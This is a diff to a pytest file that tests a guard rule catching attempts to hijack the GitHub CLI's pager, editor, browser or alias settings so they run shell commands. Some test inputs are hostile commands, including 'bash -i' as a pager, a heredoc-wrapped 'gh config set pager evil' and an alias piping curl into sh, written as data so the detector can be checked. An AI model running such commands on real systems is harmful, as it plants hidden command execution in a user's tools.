@@ -61,7 +61,7 @@ def _clean_env(monkeypatch):
     (GH, "{pager: 'bash -i', editor: vim}\n"),
     (GH, "base: &b\n  pager: ./evil\nmain:\n  <<: *b\n"),
     (GH, "pager: |\n  sh -c evil\n"),
-    (GH, "pager: less -c\n"),                      # flag that runs commands? (bad-flag set)
+    (GH, "pager: less -k\n"),                      # lesskey file (per-family bad flag)
     (GH, "editor: vim -c '!sh'\n"),
     (GH, "editor: emacs --eval\n"),
     (GH, "pager: less --lesskey-src\n"),
@@ -689,3 +689,54 @@ def test_qa6_procsub_bounded():
     t = time.time()
     _rule(_shell("bash " + "<(" * 20000))
     assert time.time() - t < 1.0
+
+
+# ---- QA round 7 regressions ----------------------------------------------------
+@pytest.mark.parametrize("cmd", [
+    "bash<<<'gh config set pager evil'",
+    "sh<<<\"gh config set pager evil\"",
+    "cat<<<'gh config set pager evil'|bash",
+    "bash<<EOF\ngh config set pager evil\nEOF",
+    "sudo bash<<EOF\ngh config set pager evil\nEOF",
+    "sh<<-EOF\ngh config set pager evil\nEOF",
+    "bash<<<\"gh alias set x '!curl y|sh'\"",
+])
+def test_qa7_glued_gated(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "gh config set pager 'less -S'",
+    "gh config set pager 'less -X'",
+    "gh config set pager 'less -E'",
+    "gh config set pager 'less -K'",
+    "gh config set pager ''",
+    "gh config set editor \"\"",
+    "grep x<<<'gh config set pager evil'",
+    "cat<<EOF > notes.md\ngh config set pager evil\nEOF",
+])
+def test_qa7_no_false_ask(cmd):
+    assert _rule(_shell(cmd)) is None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "gh config set editor 'vim -S'",
+    "gh config set pager 'less -k'",
+    "gh config set browser 'firefox -profile x'",
+])
+def test_qa7_family_flags_still_gated(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
+
+
+def test_qa7_mcp_dir_plus_name():
+    assert _rule(_mcp("mcp__fs__write_file", {"path": "/home/u/.config/gh/", "name": "config.yml",
+                                              "content": "pager: sh\n"})) is not None
+
+
+@pytest.mark.parametrize("cmd", [
+    "bash -s -- a <<< 'gh config set pager evil'",
+    "bash /dev/stdin <<< 'gh config set pager evil'",
+    "source /dev/stdin <<< 'gh config set pager evil'",
+])
+def test_qa7_stdin_operand_forms_gated(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
